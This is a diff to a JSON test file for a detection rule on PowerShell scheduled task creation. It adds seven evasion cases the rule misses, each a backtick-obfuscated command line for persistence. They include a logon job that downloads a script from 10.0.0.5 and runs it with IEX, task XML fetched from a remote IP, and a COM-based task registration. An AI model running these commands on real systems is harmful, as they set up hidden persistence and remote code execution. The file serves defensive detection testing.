@@ -7,7 +7,7 @@
   "tests": 12
  },
  "automaton_sha256": "6e4f075657a61bb57c37feac349d0555b1bfa7b751c202ab796b10eabf003963",
- "digest": "2537fd1d39355f66dad4f3af0a8751d4883dc55aad214598a2f60dda3d03c752",
+ "digest": "8f927e714b7be8e75fca4008a73c6a6a405b7ac1700278acbbd4bc484a7bf5c5",
  "format": 1,
  "kind": "rule",
  "rule": "T1053.005_powershell_scheduled_task_creation",
@@ -86,6 +86,62 @@
    },
    "fires": false,
    "name": "behaviour Quoted part inside the cmdlet name #1"
+  },
+  {
+   "event": {
+    "CommandLine": "powershell.exe -c Register-Sc`heduledTask -TaskName u -Action (New-Schedu`ledTaskAction -Execute calc.exe)",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+   },
+   "fires": false,
+   "name": "behaviour Backtick inside the cmdlet name #1"
+  },
+  {
+   "event": {
+    "CommandLine": "powershell.exe -c Register-ScheduledTask -TaskName u -Action (New-Schedul`EdTaskAction -Execute calc.exe)",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+   },
+   "fires": false,
+   "name": "behaviour Backtick inside the cmdlet name #2"
+  },
+  {
+   "event": {
+    "CommandLine": "powershell.exe -c Register-ScheduledTask -TaskName u -Xml (Get-Content C:\\Users\\Pub`lic\\u.xml -Raw)",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+   },
+   "fires": false,
+   "name": "behaviour Backtick inside the payload path or URL #1"
+  },
+  {
+   "event": {
+    "CommandLine": "powershell.exe -c Register-ScheduledTask -TaskName u -Xml (Invoke-WebRequest https`://203.0.113.10/u.xml -UseBasicParsing).Content",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+   },
+   "fires": false,
+   "name": "behaviour Backtick inside the payload path or URL #2"
+  },
+  {
+   "event": {
+    "CommandLine": "powershell.exe -c Register-ScheduledTask -TaskName u -Xml (Get-Content ${env:TE`MP}\\u.xml -Raw)",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+   },
+   "fires": false,
+   "name": "behaviour Backtick inside the payload path or URL #3"
+  },
+  {
+   "event": {
+    "CommandLine": "powershell.exe -c \"$s=New-Object -ComObject Sched`ule.Service;$s.Connect();$t=$s.NewTask(0);$a=$t.Actions.Create(0);$a.Path='C:\\Users\\Public\\u.exe';$s.GetFolder('\\').RegisterTaskDefinition('Updater',$t,6,$null,$null,3)\"",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+   },
+   "fires": false,
+   "name": "behaviour Task Scheduler COM object, backtick inside the ProgID #1"
+  },
+  {
+   "event": {
+    "CommandLine": "powershell.exe -c \"Register-Sche`duledJob -Name Updater -ScriptBlock { IEX (iwr http://10.0.0.5/a.ps1) } -Trigger (New-JobTrigger -AtLogOn)\"",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+   },
+   "fires": false,
+   "name": "behaviour Register-ScheduledJob, backtick inside the name #1"
   },
   {
    "event": {
